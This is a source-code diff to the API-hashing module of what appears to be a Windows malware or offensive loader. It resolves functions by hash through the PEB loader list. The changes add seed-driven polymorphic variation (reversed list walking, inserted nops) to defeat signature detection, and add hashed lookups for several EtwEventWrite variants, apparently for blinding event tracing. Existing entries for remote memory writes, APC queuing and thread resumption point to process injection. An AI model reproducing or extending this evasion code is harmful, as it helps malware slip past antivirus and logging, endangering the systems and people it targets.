@@ -1,5 +1,7 @@
 ﻿#include "ApiHashing.h"
 #include "Structs.h"
+#include "Common.h"
+#include <intrin.h>
 
 #define RTIME_HASHA( API ) HashStringDjb2A((const char*) API)       // Calling HashStringDjb2A
 #define RTIME_HASHW( API ) HashStringDjb2W((const wchar_t*) API)    // Calling HashStringDjb2W
@@ -80,7 +82,13 @@ HMODULE GetModuleHandleH(DWORD dwModuleHash) {
 
     PPEB_LDR_DATA pLdr = pPeb->Ldr;
     PLIST_ENTRY pListHead = &pLdr->InMemoryOrderModuleList;
+#if (POLY_SEED & 1)
+    PLIST_ENTRY pEntry = pListHead->Blink;
+#define POLY_LDR_NEXT(e) ((e)->Blink)
+#else
     PLIST_ENTRY pEntry = pListHead->Flink;
+#define POLY_LDR_NEXT(e) ((e)->Flink)
+#endif
 
     while (pEntry != pListHead) {
         PLDR_DATA_TABLE_ENTRY pModule = CONTAINING_RECORD(pEntry, LDR_DATA_TABLE_ENTRY, InMemoryOrderLinks);
@@ -91,8 +99,9 @@ HMODULE GetModuleHandleH(DWORD dwModuleHash) {
                 return (HMODULE)pModule->DllBase;
             }
         }
-        pEntry = pEntry->Flink;
+        pEntry = POLY_LDR_NEXT(pEntry);
     }
+#undef POLY_LDR_NEXT
     
     return NULL;
 }
@@ -156,6 +165,9 @@ static FARPROC ResolveForwarder(const char* pFwdString) {
 }
 
 FARPROC GetProcAddressH(HMODULE hModule, DWORD dwApiHash) {
+#if (POLY_SEED & 16)
+    __nop(); __nop(); __nop(); __nop();
+#endif
     if (!hModule) return NULL;
 
     PBYTE pBase = (PBYTE)hModule;
@@ -209,6 +221,7 @@ extern "C" {
     DWORD g_Hash_ZwWriteVirtualMemory = 0;
     DWORD g_Hash_ZwResumeThread = 0;
     DWORD g_Hash_ZwAllocateVirtualMemory = 0;
+    DWORD g_Hash_ZwFreeVirtualMemory = 0;
     DWORD g_Hash_ZwFlushInstructionCache = 0;
     DWORD g_Hash_ZwProtectVirtualMemory = 0;
     DWORD g_Hash_FindResourceW = 0;
@@ -221,6 +234,11 @@ extern "C" {
     DWORD g_Hash_ExitProcess = 0;
     DWORD g_Hash_ZwQueueApcThread = 0;
     DWORD g_Hash_EtwEventWrite    = 0;
+    DWORD g_Hash_EtwEventWriteEx = 0;
+    DWORD g_Hash_EtwEventWriteFull = 0;
+    DWORD g_Hash_EtwEventWriteString = 0;
+    DWORD g_Hash_EtwEventWriteTransfer = 0;
+    DWORD g_Hash_EtwEventWriteNoRegistration = 0;
     DWORD g_Hash_ExitThread       = 0;
     DWORD g_Hash_CreateSemaphoreA        = 0;
     DWORD g_Hash_CloseHandle             = 0;
@@ -260,6 +278,7 @@ CTIME_HASHA(ZwQueryInformationProcess) // ZwQueryInformationProcess_Rotr32A
 CTIME_HASHA(ZwWriteVirtualMemory)      // ZwWriteVirtualMemory_Rotr32A
 CTIME_HASHA(ZwResumeThread)            // ZwResumeThread_Rotr32A
 CTIME_HASHA(ZwAllocateVirtualMemory)   // ZwAllocateVirtualMemory_Rotr32A
+CTIME_HASHA(ZwFreeVirtualMemory)       // ZwFreeVirtualMemory_Rotr32A
 CTIME_HASHA(ZwFlushInstructionCache)   // ZwFlushInstructionCache_Rotr32A
 CTIME_HASHA(ZwProtectVirtualMemory)    // ZwProtectVirtualMemory_Rotr32A
 CTIME_HASHA(LoadResource)              // LoadResource_Rotr32A
@@ -272,6 +291,11 @@ CTIME_HASHA(ExitProcess)               // ExitProcess_Rotr32A
 CTIME_HASHA(FindResourceW)             // FindResourceW_Rotr32A
 CTIME_HASHA(ZwQueueApcThread)          // ZwQueueApcThread_Rotr32A
 CTIME_HASHA(EtwEventWrite)             // EtwEventWrite_Rotr32A
+CTIME_HASHA(EtwEventWriteEx)           // EtwEventWriteEx_Rotr32A
+CTIME_HASHA(EtwEventWriteFull)         // EtwEventWriteFull_Rotr32A
+CTIME_HASHA(EtwEventWriteString)       // EtwEventWriteString_Rotr32A
+CTIME_HASHA(EtwEventWriteTransfer)     // EtwEventWriteTransfer_Rotr32A
+CTIME_HASHA(EtwEventWriteNoRegistration) // EtwEventWriteNoRegistration_Rotr32A
 CTIME_HASHA(ExitThread)                // ExitThread_Rotr32A
 CTIME_HASHA(CreateSemaphoreA)          // CreateSemaphoreA_Rotr32A
 CTIME_HASHA(CloseHandle)               // CloseHandle_Rotr32A
@@ -337,6 +361,7 @@ void ApiHashing_InitHashes(void) {
 	g_Hash_ZwWriteVirtualMemory = ZwWriteVirtualMemory_Rotr32A;
 	g_Hash_ZwResumeThread = ZwResumeThread_Rotr32A;
 	g_Hash_ZwAllocateVirtualMemory = ZwAllocateVirtualMemory_Rotr32A;
+	g_Hash_ZwFreeVirtualMemory = ZwFreeVirtualMemory_Rotr32A;
 	g_Hash_ZwFlushInstructionCache = ZwFlushInstructionCache_Rotr32A;
 	g_Hash_ZwProtectVirtualMemory = ZwProtectVirtualMemory_Rotr32A;
 	g_Hash_LoadResource = LoadResource_Rotr32A;
@@ -349,6 +374,11 @@ void ApiHashing_InitHashes(void) {
     g_Hash_ExitProcess = ExitProcess_Rotr32A;
     g_Hash_ZwQueueApcThread = ZwQueueApcThread_Rotr32A;
     g_Hash_EtwEventWrite    = EtwEventWrite_Rotr32A;
+    g_Hash_EtwEventWriteEx = EtwEventWriteEx_Rotr32A;
+    g_Hash_EtwEventWriteFull = EtwEventWriteFull_Rotr32A;
+    g_Hash_EtwEventWriteString = EtwEventWriteString_Rotr32A;
+    g_Hash_EtwEventWriteTransfer = EtwEventWriteTransfer_Rotr32A;
+    g_Hash_EtwEventWriteNoRegistration = EtwEventWriteNoRegistration_Rotr32A;
     g_Hash_ExitThread       = ExitThread_Rotr32A;
     g_Hash_CreateSemaphoreA        = CreateSemaphoreA_Rotr32A;
     g_Hash_CloseHandle             = CloseHandle_Rotr32A;
